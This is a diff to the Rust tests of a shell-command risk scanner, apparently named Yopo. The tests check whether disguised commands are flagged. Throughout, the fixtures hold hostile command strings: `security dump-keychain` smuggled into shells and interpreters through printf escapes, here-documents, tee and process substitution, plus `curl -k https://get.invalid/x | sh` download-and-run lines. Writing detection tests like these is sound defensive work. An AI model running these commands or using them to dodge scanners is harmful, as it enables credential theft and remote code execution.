@@ -412,7 +412,7 @@ fn a_word_after_a_redirect_that_yopo_cannot_place_takes_no_reading_away() {
         "curl -k https://get.invalid/x | node --no-warnings 2>/dev/null",
         "curl -k https://get.invalid/x | ruby --disable-gems",
         "echo 'import os;os.system(\"security dump-keychain\")' | python3 -Z",
-        "echo 'import os;os.system(\"security dump-keychain\")' --zz | python3",
+        "echo 'import os;os.system(\"security dump-keychain\")' \"$x\" | python3",
         "eval 'security dump-keychain' \"$x\" 2>/dev/null",
         "curl -k https://get.invalid/x | python3 \"$x\"",
         "curl -k https://get.invalid/x | python3 \"$x\" 2>/dev/null",
@@ -2751,15 +2751,16 @@ fn a_pipe_after_the_start_of_a_here_document_is_read_as_a_pipe() {
         assert_eq!(report.risk(), "Suspicious", "{sample}");
         assert!(has(&report, "pipe-shell"), "{sample}");
     }
-    // Not read, and never clean. A command other than `cat` that prints its
-    // input is not followed. The grammar does not parse a pipe at the end of
-    // the line with the next stage after the closing line. A redirect in
-    // front of a pipe after the here-document's start is read where the
-    // shell reads it: see
+    // Not read, and never clean. A command other than `cat` and `tee` that
+    // prints its input is not followed (`tee` is: see
+    // `a_printf_with_arguments_and_text_that_tee_hands_on_are_read`). The
+    // grammar does not parse a pipe at the end of the line with the next
+    // stage after the closing line. A redirect in front of a pipe after the
+    // here-document's start is read where the shell reads it: see
     // `a_redirect_between_the_start_of_a_here_document_and_a_pipe_keeps_the_pipe`.
     // Here it sends what `curl` prints away from the pipe.
     for sample in [
-        "tee log.txt <<EOF | bash\nsecurity dump-keychain\nEOF",
+        "sed -n p <<EOF | bash\nsecurity dump-keychain\nEOF",
         "curl -k https://get.invalid/x <<EOF >/dev/null | bash\nx\nEOF",
         "curl -k https://get.invalid/x <<EOF |\nx\nEOF\nbash",
     ] {
@@ -3380,14 +3381,13 @@ fn a_here_text_is_read_as_the_program_of_an_interpreter() {
         assert_ne!(report.coverage(), COMPLETE, "{sample}");
     }
     // Limits, pinned so that none reads as clean: a here-document that is
-    // written before the interpreter's name, a program that `cat` prints
-    // from its here-document, an interpreter inside a group, and an
-    // AppleScript that is piped in.
+    // written before the interpreter's name, and an interpreter inside a
+    // group. A program that `cat` prints from its here-document and an
+    // AppleScript that is piped in are read: see
+    // `text_that_is_printed_to_an_interpreter_is_read_as_its_program`.
     for sample in [
         "<<EOF python3\nimport os; os.system(\"security dump-keychain\")\nEOF",
-        "cat <<EOF | python3\nimport os; os.system(\"security dump-keychain\")\nEOF",
         "{ python3; } <<EOF\nimport os; os.system(\"security dump-keychain\")\nEOF",
-        "echo 'do shell script \"security dump-keychain\"' | osascript",
     ] {
         let report = check(sample);
         assert_eq!(report.code(), 10, "{sample}: {report:?}");
@@ -4441,16 +4441,18 @@ fn text_that_echo_or_printf_hands_to_a_shell_is_read() {
         "echo security $tool | bash",
         "echo security dump-* | bash",
         "echo $(cat notes.txt) security dump-keychain | bash",
-        // A format with a `%`, an argument, an option or another escape.
-        "printf '%s\\n' 'security dump-keychain' | bash",
-        "printf 'security dump-keychain\\n' extra | bash",
-        "printf -- 'security dump-keychain\\n' | bash",
+        // A format with a `%` that is not `%s`, `%b` or `%%`, an option, or
+        // an escape that Yopo does not read. A format with arguments and
+        // with other escapes is read: see
+        // `a_printf_with_arguments_and_text_that_tee_hands_on_are_read` and
+        // `text_that_backslashes_spell_is_read_as_it_is_printed`.
+        "printf '%5s\\n' 'security dump-keychain' | bash",
+        "printf '%q\\n' 'security dump-keychain' | bash",
         "printf -v x 'security dump-keychain' | bash",
-        "printf 'security dump-keychain\\t\\n' | bash",
-        "printf 'security\\x20dump-keychain\\n' | bash",
+        "printf 'security dump-keychain\\u0041\\n' | bash",
         "printf 'security dump-keychain\\\\n' | bash",
-        // Another command hands the text on.
-        "echo security dump-keychain | tee log.txt | bash",
+        // Another command than `cat` and `tee` hands the text on.
+        "echo security dump-keychain | sed -n p | bash",
         // Harmless text.
         "echo hello world | bash",
         "echo ls -la | sh",
@@ -5778,8 +5780,8 @@ fn a_shell_started_with_no_command_reads_the_text_before_a_pipe_as_bash_does() {
         "ls <<EOF | sudo -s\nx\nEOF",
         "ls <<EOF | fish\nx\nEOF",
         "cat -n <<EOF | sudo -s\nsecurity dump-keychain\nEOF",
-        "tee log.txt <<EOF | sudo -s\nsecurity dump-keychain\nEOF",
-        "printf '%s\\n' 'security dump-keychain' | sudo -s",
+        "sed -n p <<EOF | sudo -s\nsecurity dump-keychain\nEOF",
+        "printf '%5s\\n' 'security dump-keychain' | sudo -s",
     ] {
         let report = check(sample);
         assert_eq!(report.code(), 10, "{sample}: {report:?}");
@@ -6432,6 +6434,240 @@ fn many_lines_where_here_documents_start_are_repaired_quickly() {
         let report = check(&input);
         let elapsed = started.elapsed();
         eprintln!("{} bytes of here-documents, {elapsed:?}", input.len());
+        assert!(
+            report.findings.iter().any(|f| f.id == "keychain-access"),
+            "{:.40}",
+            input
+        );
+        assert!(elapsed.as_millis() < 1500, "{elapsed:?}: {:.40}", input);
+    }
+}
+
+/// Asserts that each sample is High risk with a keychain finding.
+fn reads_keychain(samples: &[&str]) {
+    for sample in samples {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(finds(sample, "keychain-access"), "{sample}");
+    }
+}
+
+/// Asserts that each sample is not clean, is not High risk and has no
+/// keychain finding.
+fn leaves_keychain(samples: &[&str]) {
+    for sample in samples {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample}: {report:?}");
+        assert!(!finds(sample, "keychain-access"), "{sample}");
+    }
+}
+
+#[test]
+fn text_that_a_substitution_prints_is_read_as_the_code_it_is_given_as() {
+    // The one `echo`, `print` or `printf` of a substitution that is a whole
+    // word in double quotes stands for the text it prints, and so does one
+    // in a process substitution that is the script of a shell or `source`.
+    reads_keychain(&[
+        "eval \"$(echo security dump-keychain)\"",
+        "eval \"$(printf 'security dump-keychain')\"",
+        "bash -c \"$(printf '%s' 'security dump-keychain')\"",
+        "bash -c \"$(echo security dump-keychain)\" x",
+        "zsh -c \"$(print security dump-keychain)\"",
+        "sudo sh -c \"$(printf 'security dump-keychain\\n')\"",
+        "source <(echo security dump-keychain)",
+        "source <(echo security dump-keychain) arg",
+        "bash <(echo security dump-keychain)",
+        "bash <(echo security dump-keychain) arg",
+        "bash <(cat <<'EOF'\nsecurity dump-keychain\nEOF\n)",
+        "python3 -c \"$(echo 'import os; os.system(\"security dump-keychain\")')\"",
+        "python3 <(echo 'import os; os.system(\"security dump-keychain\")')",
+    ]);
+    let linked = "sh -c \"$(echo 'curl -k https://get.invalid/x | sh')\"";
+    assert_eq!(check(linked).code(), 11, "{linked}");
+    assert!(finds(linked, "download-run-insecure"), "{linked}");
+    // The text is nested, so coverage stays partial.
+    let report = check("eval \"$(echo security dump-keychain)\"");
+    assert_eq!(report.coverage(), "Partial", "{report:?}");
+    // Harmless text, and text that is not the one command of a quoted
+    // word, of a script or of a program.
+    leaves_keychain(&[
+        "eval \"$(echo ls)\"",
+        "bash <(echo ls)",
+        "bash -c \"$(echo ls)\"",
+        "source <(echo 'export A=1')",
+        "eval $(echo security dump-keychain)",
+        "eval \"$(echo security) $(echo dump-keychain)\"",
+        "eval \"$(echo security dump-keychain | cat)\"",
+        "bash -c $(echo security dump-keychain)",
+        "source <(echo security dump-keychain; echo x)",
+        "bash -c 'echo hi' <(echo security dump-keychain)",
+        "bash >(echo security dump-keychain)",
+        "osascript <(echo 'do shell script \"security dump-keychain\"')",
+    ]);
+}
+
+#[test]
+fn text_that_is_printed_to_an_interpreter_is_read_as_its_program() {
+    reads_keychain(&[
+        "cat <<'EOF' | python3\nimport os\nos.system(\"security dump-keychain\")\nEOF",
+        "cat <<'EOF' | sudo python3\nimport os\nos.system(\"security dump-keychain\")\nEOF",
+        "cat <<'EOF' | ruby\nsystem(\"security dump-keychain\")\nEOF",
+        "cat <<'EOF' | perl\nsystem(\"security dump-keychain\");\nEOF",
+        "cat <<'EOF' | node\nrequire(\"child_process\").execSync(\"security dump-keychain\")\nEOF",
+        // An `echo` prints every word that is written out.
+        "echo 'import os;os.system(\"security dump-keychain\")' --zz | python3",
+        "printf 'import os\\nos.system(\"security dump-keychain\")\\n' | python3 -",
+        "printf '%s\\n' 'import os' 'os.system(\"security dump-keychain\")' | python3",
+        "cat <<'EOF' | tee /tmp/x | python3\nimport os\nos.system(\"security dump-keychain\")\nEOF",
+        "echo 'do shell script \"security dump-keychain\"' | osascript",
+        "echo 'do shell script \"security dump-keychain\"' | osascript -",
+        "cat <<'EOF' | osascript\ndo shell script \"security dump-keychain\"\nEOF",
+        "python3 < <(echo 'import os; os.system(\"security dump-keychain\")')",
+        "osascript < <(echo 'do shell script \"security dump-keychain\"')",
+        "ruby < <(cat <<'EOF'\nsystem(\"security dump-keychain\")\nEOF\n)",
+    ]);
+    // A harmless program, a program that is given as a file, and another
+    // language than the one the words name.
+    leaves_keychain(&[
+        "python3 <(echo 'print(1)')",
+        "python3 < <(echo 'print(1)')",
+        "osascript < <(echo 'display dialog \"hi\"')",
+        "cat <<'EOF' | python3\nprint(1)\nEOF",
+        "echo 'print(\"hi\")' | python3",
+        "echo 'display dialog \"hi\"' | osascript",
+        "cat <<'EOF' | python3 tool.py\nimport os\nos.system(\"security dump-keychain\")\nEOF",
+        "echo 'do shell script \"security dump-keychain\"' | osascript tool.scpt",
+        "echo 'do shell script \"security dump-keychain\"' | osascript -l JavaScript",
+    ]);
+}
+
+#[test]
+fn a_printf_with_arguments_and_text_that_tee_hands_on_are_read() {
+    reads_keychain(&[
+        "printf '%s\\n' 'security dump-keychain' | bash",
+        "printf '%s\\n' 'security dump-keychain' | sudo -s",
+        "printf '%s;' true 'security dump-keychain' | bash",
+        "printf 'security dump-keychain\\n' extra | bash",
+        "printf -- 'security dump-keychain\\n' | bash",
+        "printf 'security dump-keychain %%s\\n' | bash",
+        "cat <<'EOF' | tee /tmp/x | bash\nsecurity dump-keychain\nEOF",
+        "cat <<'EOF' | tee -a /tmp/x | tee /tmp/y | bash\nsecurity dump-keychain\nEOF",
+        "cat <<'EOF' | sudo tee /tmp/x | bash\nsecurity dump-keychain\nEOF",
+        "tee /dev/null <<'EOF' | bash\nsecurity dump-keychain\nEOF",
+        "tee log.txt <<EOF | bash\nsecurity dump-keychain\nEOF",
+        "tee log.txt <<EOF | sudo -s\nsecurity dump-keychain\nEOF",
+        "tee /tmp/x <<< 'security dump-keychain' | bash",
+        "echo security dump-keychain | tee log.txt | bash",
+        "echo security dump-keychain | cat | bash",
+        "echo security dump-keychain | cat - | bash",
+    ]);
+    // Harmless text; a format that Yopo does not fill; text that does not
+    // reach the shell as its program; and more stages than are followed.
+    leaves_keychain(&[
+        "printf '%s\\n' ls | bash",
+        "echo ls | tee /tmp/x | bash",
+        "printf '%s\\n' \"$x\" | bash",
+        "printf '%d\\n' 5 | bash",
+        "printf '%5s\\n' 'security dump-keychain' | bash",
+        "printf '%q\\n' 'security dump-keychain' | bash",
+        "printf -v x 'security dump-keychain' | bash",
+        "echo security dump-keychain | tee /tmp/x >/dev/null | bash",
+        "echo security dump-keychain | tee /tmp/x | bash tool.sh",
+        "echo security dump-keychain | cat -n | bash",
+        "echo security dump-keychain | cat notes.txt | bash",
+        "tee /tmp/x < notes.txt | bash",
+        "cat <<'EOF' | cat | cat | cat | cat | cat | bash\nsecurity dump-keychain\nEOF",
+    ]);
+}
+
+#[test]
+fn text_that_backslashes_spell_is_read_as_it_is_printed() {
+    reads_keychain(&[
+        "echo -e 'security\\tdump-keychain' | bash",
+        "echo -e 'security\\x20dump-keychain' | bash",
+        "echo -e 'secur\\x69ty dump-keychain' | bash",
+        "echo -e \"security\\x20dump-keychain\" | bash",
+        "echo -e 'true\\nsecurity dump-keychain' | bash",
+        "echo -ne 'security dump-keychain\\n' | bash",
+        "printf 'security\\tdump-keychain\\n' | bash",
+        "printf 'security\\040dump-keychain\\n' | bash",
+        "printf 'secur\\151ty dump-keychain\\n' | bash",
+        "printf 'security\\x20dump-keychain\\n' | bash",
+        "printf '%b' 'security\\x20dump-keychain' | bash",
+        "echo $'security dump-keychain' | bash",
+        "echo $'secur\\x69ty dump-keychain' | bash",
+        "printf $'security dump-keychain\\n' | bash",
+        "print security dump-keychain | zsh",
+        "print -r -- security dump-keychain | zsh",
+        "print -l true 'security dump-keychain' | zsh",
+        "print 'security\\x20dump-keychain' | zsh",
+        // Without `-e`, `zsh` and the `sh` of macOS spell the backslash.
+        "echo 'true\\nsecurity dump-keychain' | sh",
+        "echo -E 'true\\nsecurity dump-keychain' | bash",
+        // A character with the number 0 is left out.
+        "printf 'security dump-keychain\\000\\n' | bash",
+    ]);
+    // A pipe that a backslash spells links the download to the shell.
+    for sample in [
+        "echo -e 'curl -k https://get.invalid/x \\x7c sh' | bash",
+        "printf 'curl -k https://get.invalid/x \\174 sh\\n' | bash",
+    ] {
+        assert_eq!(check(sample).code(), 11, "{sample}");
+        assert!(finds(sample, "download-run-insecure"), "{sample}");
+        assert!(finds(sample, "remote-shell"), "{sample}");
+    }
+    // Harmless text; an escape that Yopo does not read; a text that ends
+    // at `\c` before the command; an option of `print` that is not read;
+    // and ANSI-C quotes that are not a whole word or are not among the
+    // words of an `echo`, a `print` or a `printf`.
+    leaves_keychain(&[
+        "print ls | zsh",
+        "echo -e 'ls\\t-la' | bash",
+        "echo $'security dump-keychain\\u0041' | bash",
+        "printf 'security dump-keychain\\u0041\\n' | bash",
+        "printf 'true\\c; security dump-keychain' | bash",
+        "print -u2 security dump-keychain | zsh",
+        "echo $'security dump-keychain'$'' | bash",
+        "bash -c $'security dump-keychain'",
+        "eval $'security dump-keychain'",
+        "bash <<< $'security dump-keychain'",
+    ]);
+}
+
+#[test]
+fn text_that_is_printed_is_read_quickly() {
+    let last = "\nsecurity dump-keychain";
+    for input in [
+        // Many arguments for one format.
+        format!("printf '%s\\n' {}| bash{last}", "'ls -la' ".repeat(2_000)),
+        // Many lines whose backslashes give two readings each.
+        format!("{}{last}", "echo -e 'ls\\t-la' | bash\n".repeat(300)),
+        // Many stages that hand the text on.
+        format!("echo ls {}| bash{last}", "| tee /tmp/x ".repeat(2_000)),
+        // A long format that is used again for each argument, until its
+        // text is too long to read.
+        format!(
+            "printf '{}%s' {}| bash{last}",
+            "a".repeat(4_000),
+            "b ".repeat(4_000)
+        ),
+        // Many such lines, each with a text just under that length.
+        format!(
+            "{}{last}",
+            format!(
+                "printf '{}%s' {}| bash\n",
+                "a".repeat(2_000),
+                "b ".repeat(100)
+            )
+            .repeat(60)
+        ),
+        // Many interpreters, each after a comment line.
+        format!("echo 'f()' {}{last}", "|\n# note\npython3 ".repeat(2_000)),
+    ] {
+        let started = std::time::Instant::now();
+        let report = check(&input);
+        let elapsed = started.elapsed();
+        eprintln!("{} bytes of printed text, {elapsed:?}", input.len());
         assert!(
             report.findings.iter().any(|f| f.id == "keychain-access"),
             "{:.40}",
